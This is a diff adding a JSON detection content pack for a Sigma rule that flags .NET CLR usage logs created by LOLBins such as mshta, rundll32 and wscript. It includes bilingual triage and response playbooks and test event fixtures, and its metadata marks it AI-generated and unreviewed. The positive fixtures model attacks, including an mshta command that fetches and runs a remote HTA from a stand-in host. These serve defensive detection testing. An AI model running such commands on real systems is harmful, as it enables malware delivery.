@@ -1,0 +1,133 @@
+{
+  "rule": {
+    "id": "e0b06658-7d1d-4cd3-bf15-03467507ff7c",
+    "title": "Suspicious DotNET CLR Usage Log Artifact",
+    "level": "high",
+    "status": "test",
+    "author": "frack113, omkar72, oscd.community, Wojciech Lesicki",
+    "path": "windows/file/file_event/file_event_win_net_cli_artefact.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/file/file_event/file_event_win_net_cli_artefact.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1218"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "El CLR de .NET creó un archivo de Usage Log para un host de scripts o LOLBin como mshta, rundll32, regsvr32 o wscript. Esto indica que ese binario cargó código .NET, algo inusual y frecuentemente asociado a la ejecución de payloads .NET en memoria.",
+      "what_it_detects": "Eventos de creación de archivos cuyo TargetFilename termina en \\UsageLogs\\<proceso>.exe.log para cmstp, cscript, mshta, msxsl, regsvr32, rundll32, svchost, wscript o wmic. Se excluyen las acciones personalizadas administradas legítimas de rundll32 lanzadas por MsiExec.",
+      "why_it_matters": "Los atacantes usan binarios firmados de Windows para ejecutar código por proxy (T1218, System Binary Proxy Execution) y cargar ensamblados .NET en memoria, por ejemplo con scripts tipo DotNetToJScript. El usage log del CLR deja un rastro persistente de esa actividad.",
+      "triage_steps": [
+        "Revise TargetFilename para identificar el proceso y el perfil de usuario. Luego ubique en el host el proceso que creó el archivo (Image, ProcessId).",
+        "Analice el CommandLine, el ParentImage y el ParentCommandLine de ese proceso. Busque URLs remotas, archivos .hta/.js/.vbs/.sct/.xsl o exports de DLL con nombres inusuales.",
+        "Revise la cadena de procesos padre en busca de Office, navegadores, clientes de correo o descompresores que hayan lanzado el LOLBin.",
+        "Pivote en el mismo host desde 15 minutos antes hasta 15 minutos después: conexiones de red, consultas DNS, archivos nuevos en Temp/AppData y procesos hijos del LOLBin.",
+        "Verifique los inicios de sesión recientes del usuario y busque alertas previas del mismo usuario o host.",
+        "Obtenga los hashes de los scripts o DLL referenciados en la línea de comandos y consúltelos en threat intelligence y en un sandbox."
+      ],
+      "false_positives": [
+        "MsiExec que lanza rundll32 con zzzzInvokeManagedCustomActionOutOfProc durante instalaciones. Verifique que los campos del filtro se hayan enriquecido correctamente.",
+        "Scripts administrativos legítimos (cscript/wscript) o herramientas WMIC que cargan componentes .NET.",
+        "Agentes de despliegue o gestión de software que usan rundll32 o regsvr32 para registrar componentes COM .NET."
+      ],
+      "response_steps": [
+        "Confirme si la actividad es maliciosa revisando el script o la DLL referenciados y las conexiones salientes.",
+        "Si se confirma, aísle el endpoint y suspenda o finalice el proceso, capturando la memoria antes si es posible.",
+        "Elimine los payloads descargados y la persistencia (claves Run, tareas programadas, suscripciones WMI) y restablezca las credenciales del usuario afectado.",
+        "Busque los mismos artefactos UsageLogs y hashes en otros hosts, luego restaure el equipo y manténgalo en monitoreo."
+      ],
+      "severity_rationale": "El nivel alto es adecuado porque es raro que estos LOLBins carguen .NET de forma legítima, y hacerlo indica con fuerza la ejecución por proxy de payloads en memoria."
+    },
+    "en": {
+      "summary": "The .NET CLR wrote a Usage Log file for a script host or LOLBin such as mshta, rundll32, regsvr32 or wscript. This means that binary loaded .NET code, which is unusual and often points to in-memory .NET payload execution.",
+      "what_it_detects": "File creation events where TargetFilename ends in \\UsageLogs\\<process>.exe.log for cmstp, cscript, mshta, msxsl, regsvr32, rundll32, svchost, wscript or wmic. Benign MsiExec-spawned rundll32 managed custom actions are excluded.",
+      "why_it_matters": "Attackers use signed Windows binaries to proxy execution (T1218, System Binary Proxy Execution) and load .NET assemblies in memory, for example through DotNetToJScript-style scripts. The CLR usage log is a durable trace of that activity.",
+      "triage_steps": [
+        "Read TargetFilename to identify the process and user profile path, then find the process that created the file (Image, ProcessId) on the host.",
+        "Review that process's CommandLine, ParentImage and ParentCommandLine. Look for remote URLs, .hta/.js/.vbs/.sct/.xsl files, or DLL exports with unusual names.",
+        "Check the parent chain for Office apps, browsers, email clients or archive tools that launched the LOLBin.",
+        "Pivot on the same host from 15 minutes before to 15 minutes after: network connections, DNS queries, new files in Temp/AppData, and child processes of the LOLBin.",
+        "Check the user's recent logons and look for earlier alerts on the same user or host.",
+        "Collect hashes of any script or DLL referenced on the command line and check them against threat intelligence and sandbox results."
+      ],
+      "false_positives": [
+        "MsiExec launching rundll32 with zzzzInvokeManagedCustomActionOutOfProc during installers. Check that the filter fields were enriched correctly.",
+        "Legitimate admin scripts (cscript/wscript) or WMIC tools that load .NET components.",
+        "Software deployment or management agents that use rundll32 or regsvr32 to register .NET COM components."
+      ],
+      "response_steps": [
+        "Confirm maliciousness by reviewing the referenced script or DLL and any outbound connections.",
+        "If confirmed, isolate the endpoint and suspend or kill the offending process after capturing memory if possible.",
+        "Remove dropped payloads and any persistence such as Run keys, scheduled tasks or WMI subscriptions, and reset the affected user's credentials.",
+        "Hunt for the same UsageLogs artifacts and hashes across other hosts, then restore the host and monitor it."
+      ],
+      "severity_rationale": "High fits because .NET loading inside these LOLBins rarely happens legitimately and strongly indicates proxy execution of in-memory payloads."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "mshta.exe loads .NET from a remote HTA and the CLR writes its usage log",
+        "event": {
+          "EventID": 11,
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Windows\\System32\\mshta.exe",
+          "CommandLine": "mshta.exe http://update.example.com/invoice.hta",
+          "ParentImage": "C:\\Windows\\explorer.exe",
+          "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+          "TargetFilename": "C:\\Users\\jperez\\AppData\\Local\\Microsoft\\CLR_v4.0_32\\UsageLogs\\mshta.exe.log"
+        }
+      },
+      {
+        "description": "wscript.exe launched from Outlook loads .NET, which creates the wscript usage log",
+        "event": {
+          "EventID": 11,
+          "Computer": "WS-0207.andes.example.com",
+          "User": "ANDES\\mrojas",
+          "Image": "C:\\Windows\\System32\\wscript.exe",
+          "CommandLine": "\"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\mrojas\\AppData\\Local\\Temp\\Temp1_order.zip\\order.js\"",
+          "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+          "ParentCommandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\"",
+          "TargetFilename": "C:\\Users\\mrojas\\AppData\\Local\\Microsoft\\CLR_v4.0\\UsageLogs\\wscript.exe.log"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Legitimate MSI managed custom action: rundll32 spawned by MsiExec -Embedding with zzzzInvokeManagedCustomActionOutOfProc, so the filter excludes it",
+        "event": {
+          "EventID": 11,
+          "Computer": "WS-0142.andes.example.com",
+          "User": "NT AUTHORITY\\SYSTEM",
+          "Image": "C:\\Windows\\SysWOW64\\rundll32.exe",
+          "CommandLine": "rundll32.exe \"C:\\Windows\\Installer\\MSI4F2A.tmp\",zzzzInvokeManagedCustomActionOutOfProc SfxCA_1234567 12 CustomActions!CustomActions.Install C:\\Windows\\Temp\\setup.log",
+          "ParentImage": "C:\\Windows\\System32\\MsiExec.exe",
+          "ParentCommandLine": "C:\\Windows\\syswow64\\MsiExec.exe -Embedding 6B1C2D3E4F5A6B7C8D9E E Global\\MSI0000",
+          "TargetFilename": "C:\\Windows\\System32\\config\\systemprofile\\AppData\\Local\\Microsoft\\CLR_v4.0_32\\UsageLogs\\rundll32.exe.log"
+        }
+      },
+      {
+        "description": "CLR usage log for powershell.exe, which is not in the monitored list",
+        "event": {
+          "EventID": 11,
+          "Computer": "WS-0142.andes.example.com",
+          "User": "ANDES\\jperez",
+          "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "CommandLine": "powershell.exe -NoProfile",
+          "ParentImage": "C:\\Windows\\explorer.exe",
+          "ParentCommandLine": "C:\\Windows\\Explorer.EXE",
+          "TargetFilename": "C:\\Users\\jperez\\AppData\\Local\\Microsoft\\CLR_v4.0\\UsageLogs\\powershell.exe.log"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
